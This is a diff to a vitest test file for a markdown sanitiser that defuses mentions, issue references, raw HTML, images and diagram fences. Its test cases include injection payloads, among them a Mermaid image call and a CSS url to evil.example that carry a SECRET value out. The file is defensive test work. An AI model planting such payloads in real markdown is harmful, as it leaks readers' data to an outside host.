@@ -1,22 +1,30 @@
 import { expect, it } from 'vitest'
-import { forgeSafe } from './forge-text.js'
+import { forgeLine, forgeSafe } from './forge-text.js'
 
 const Z = '​'
 /** the text as a person reads it */
 const seen = (s: string) => s.replaceAll(Z, '')
 
 /**
- * What the forge could still act on, whatever it takes for code or prose: checked on the text
- * with its entities decoded and its backslash escapes dropped, anywhere in it.
+ * What the forge could still act on, whatever it takes for code or prose. Written from the
+ * forge's grammar, not from the function under test: checked on the text as it is, with its
+ * entities decoded (CommonMark 6.2: only with the `;`), and with its backslash escapes dropped.
  */
 function active(out: string): string[] {
   const decoded = out
-    .replace(/&#(\d+);/g, (_, n: string) => String.fromCodePoint(Number(n)))
-    .replace(/&#x([0-9a-f]+);/gi, (_, n: string) => String.fromCodePoint(Number.parseInt(n, 16)))
+    .replace(/&#(\d{1,7});/g, (_, n: string) => String.fromCodePoint(Number(n)))
+    .replace(/&#x([0-9a-f]{1,6});/gi, (_, n: string) =>
+      String.fromCodePoint(Number.parseInt(n, 16)),
+    )
     .replace(/&(commat|num|lt|excl|lsqb|lbrack);/g, (_, n: string) => NAMED[n] ?? '')
   const found: string[] = []
-  for (const text of [out, decoded, decoded.replace(/\\(?=[@#<&!])/g, '')])
+  for (const text of [out, decoded, decoded.replace(/\\(?=[@#<&!])/g, '')]) {
     for (const [what, re] of Object.entries(ACTIVE)) if (re.test(text)) found.push(what)
+    // a mention starts a text or follows a non-word character (html-pipeline's MentionFilter),
+    // and a text starts anew after emphasis, a code span or an address the forge made a link
+    const nodes = text.replace(/[\w.+-]+@[\w-]+(\.[\w-]+)+/g, ' ').replace(/[_*~`]/g, ' ')
+    if (/(^|\W)@[A-Za-z0-9]/.test(nodes)) found.push('mention')
+  }
   return [...new Set(found)]
 }
 const NAMED: Record<string, string> = {
@@ -28,11 +36,14 @@ const NAMED: Record<string, string> = {
   lbrack: '[',
 }
 const ACTIVE = {
-  mention: /@[A-Za-z0-9]/,
-  reference: /#\d|GH-\d/i,
+  // all digits, then the number is over ("Autolinked references and URLs")
+  reference: /#\d+\b|GH-\d+\b/i,
   url: /\/(issues|pull|commit|discussions)\/[0-9a-f]/i,
   image: /!\[/,
-  html: /<[A-Za-z/!]/,
+  // GFM 6.6: tag, closing tag, comment, declaration, processing instruction, CDATA
+  html: /<([A-Za-z]|\/[A-Za-z]|!--|![A-Za-z]|\?|!\[CDATA\[)/,
+  // a language the forge draws, as the first word after a fence
+  drawn: /(`{3,}|~{3,})[ \t]*(mermaid|geojson|topojson|stl)/i,
 }
 
 it('breaks images and raw HTML, and reads as written', () => {
@@ -84,12 +95,54 @@ it('code is no shelter: what the forge takes for code is its own reading', () =>
     '&#64;octocat &#x40;octocat &commat;octocat &#35;12 &num;12 @&#111;ctocat #&#49;2',
     '<img src="https://evil/x"> <!-- x --> </a> <a href=x>',
     '`code` with @Injectable() and <div> stays readable',
+    // an address is a link, and the text after it starts anew; so it does after emphasis
+    'a@b.co@octocat and _a_@octocat and **a**@octocat',
+    '<![CDATA[x]]> <?php ?> <!DOCTYPE html> </div>',
+    // a diagram can name an image or a style sheet
+    '```mermaid\nflowchart TD\nA@{ img: "https://evil.example/l?d=SECRET" }\n```',
+    '~~~ Mermaid\n%%{init: {"themeCSS": "a{background:url(https://evil.example/x)}"}}%%\n~~~',
+    '   ````geojson\n{}\n````\n> ```topojson\n- ```stl',
   ]
   for (const text of cases) {
     const out = forgeSafe(text)
     expect(active(out), text).toEqual([])
     expect(seen(out), text).toBe(text)
   }
+})
+
+it('what cannot begin a mention, a reference, a tag or an entity is left as written', () => {
+  const kept = [
+    'npm i pkg@1.2.3 and git@github.com:o/r.git, mail bob@example.com',
+    'https://ci.example/build?id=1&tab=logs&page=2',
+    'cat << EOF, x < y.txt, a <= b, 1 <2, R&D, a && b, &mut x, &x;y',
+    'colour #1f2937 and #fff, the #1st, GH-1x',
+    '```ts\nconst a = 1\n```\n~~~math\nx\n~~~',
+  ]
+  for (const text of kept) expect(forgeSafe(text), text).toBe(text)
+  // what can, still is: a scoped package is written as a team is mentioned
+  expect(forgeSafe('npm i @scope/pkg@1.2.3')).toBe(`npm i @${Z}scope/pkg@${Z}1.2.3`)
+  expect(forgeSafe('@pytest.fixture Array<string> #123456')).toBe(
+    `@${Z}pytest.fixture Array<${Z}string> #${Z}123456`,
+  )
+  // (in `&#64;` the break is after the `#`: no entity either way)
+  expect(forgeSafe('&amp; &#64; &#x40; &CounterClockwiseContourIntegral;')).toBe(
+    `&${Z}amp; &#${Z}64; &${Z}#x40; &${Z}CounterClockwiseContourIntegral;`,
+  )
+  expect(forgeSafe('```mermaid\ngraph\n```')).toBe(`\`\`\`m${Z}ermaid\ngraph\n\`\`\``)
+  // `<EOF` begins a tag wherever a `>` follows (`cat <<EOF >out.txt` shows without it)
+  expect(forgeSafe('cat <<EOF >out.txt')).toBe(`cat <<${Z}EOF >out.txt`)
+  // a word too long to see its start of is not trusted to be one
+  expect(forgeSafe(`${'a'.repeat(400)}@octocat`)).toContain(`@${Z}octocat`)
+  expect(forgeSafe(`x@y ${'a'.repeat(100)}@1.0`)).toBe(`x@y ${'a'.repeat(100)}@1.0`)
+})
+
+it('a subject carries no command of another tracker', () => {
+  expect(forgeLine('PROJ-9 #close #comment done #time 1h')).toBe(
+    'PROJ-9 # close # comment done # time 1h',
+  )
+  expect(forgeLine('Fix C# build, colour #fff and #c0ffee, F# too')).toBe(
+    'Fix C# build, colour #fff and #c0ffee, F# too',
+  )
 })
 
 it('no mix of backticks, newlines, escapes and entities leaves anything active', () => {
@@ -112,6 +165,15 @@ it('no mix of backticks, newlines, escapes and entities leaves anything active',
     '(',
     ')',
     '@user',
+    'a@b.co',
+    'x',
+    '```mermaid',
+    '~~~ GeoJSON',
+    'stl',
+    '&tab=1',
+    '<<EOF',
+    '#1f2937',
+    ';',
     '@org/team',
     '#1',
     'o/r#22',
